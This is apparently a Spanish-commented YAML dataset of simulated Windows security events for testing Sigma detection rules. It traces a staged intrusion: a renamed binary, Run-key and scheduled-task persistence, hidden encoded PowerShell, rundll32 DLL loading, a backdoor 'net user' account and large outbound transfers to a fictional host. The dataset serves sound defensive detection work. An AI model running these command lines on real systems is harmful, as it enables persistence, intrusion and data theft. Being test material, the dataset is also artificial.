@@ -1,0 +1,165 @@
+# Ataque atk-014: persistencia con el binario ya renombrado (spec B6 §5)
+# — la regla rota busca "update_helper.exe" y el real es "svchost_upd.exe".
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-servidor se miden
+# los FP: los procesos legítimos no corren desde Roaming de usuario.
+
+- id: ax-014-e01
+  ts: '2026-04-22T01:33:09Z'
+  type: file_create
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7210
+  file:
+    path: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    name: svchost_upd.exe
+  hashes:
+    sha256: 2e6a9c14f7b03d58a1c6e92f4b7d03a58c1e6f92b4d7a0c3e6f92b4d7a0c3e6f
+- id: ax-014-e02
+  ts: '2026-04-22T01:33:41Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7210
+  process:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+    cmdline: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe --daemon
+  integrity: Medium
+- id: ax-014-e03
+  ts: '2026-04-22T01:34:07Z'
+  type: network_connection
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  process:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  dst:
+    ip: 185.244.25.188
+    port: 443
+    hostname: db-sync-telemetry.io
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 640
+- id: ax-014-e04
+  ts: '2026-04-22T01:34:33Z'
+  type: registry_set
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  process:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SvcHostUpd
+    data: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+- id: ax-014-e05
+  ts: '2026-04-22T01:35:12Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  parent:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 7311
+    cmdline: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-014-e06
+  ts: '2026-04-22T01:35:48Z'
+  type: file_create
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 7311
+  file:
+    path: C:\Users\svc_deploy\AppData\Roaming\cache_host.dll
+    name: cache_host.dll
+  hashes:
+    sha256: 9f3c6a02e5b81d47a0c3f6b92e5d81a4c7f0b3e6a92d5c8f1b4e7a0d3c6f9b2
+- id: ax-014-e07
+  ts: '2026-04-22T01:36:04Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  parent:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 7366
+    cmdline: rundll32.exe C:\Users\svc_deploy\AppData\Roaming\cache_host.dll,StartW
+  integrity: Medium
+- id: ax-014-e08
+  ts: '2026-04-22T01:36:52Z'
+  type: network_connection
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  process:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  dst:
+    ip: 185.244.25.188
+    port: 8443
+    hostname: db-sync-telemetry.io
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 51200
+- id: ax-014-e09
+  ts: '2026-04-22T01:37:39Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  parent:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  process:
+    image: C:\Windows\System32\schtasks.exe
+    pid: 7412
+    cmdline: schtasks.exe /create /tn "HostCacheUpdate" /tr "C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe" /sc onstart /ru SYSTEM
+  integrity: Medium
+- id: ax-014-e10
+  ts: '2026-04-22T01:37:42Z'
+  type: scheduled_task
+  host: SRV-DB-02
+  user: ACME\svc_deploy
+  process:
+    image: C:\Windows\System32\schtasks.exe
+    pid: 7412
+  task:
+    name: HostCacheUpdate
+    action: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+- id: ax-014-e11
+  ts: '2026-04-22T01:39:16Z'
+  type: process_creation
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  parent:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7477
+    cmdline: cmd.exe /c net user svc_db3 P@ssw0rd /add
+  integrity: System
+- id: ax-014-e12
+  ts: '2026-04-22T01:40:03Z'
+  type: network_connection
+  host: SRV-DB-02
+  user: NT AUTHORITY\SYSTEM
+  process:
+    image: C:\Users\svc_deploy\AppData\Roaming\svchost_upd.exe
+    pid: 7255
+  dst:
+    ip: 185.244.25.188
+    port: 443
+    hostname: db-sync-telemetry.io
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 20971520
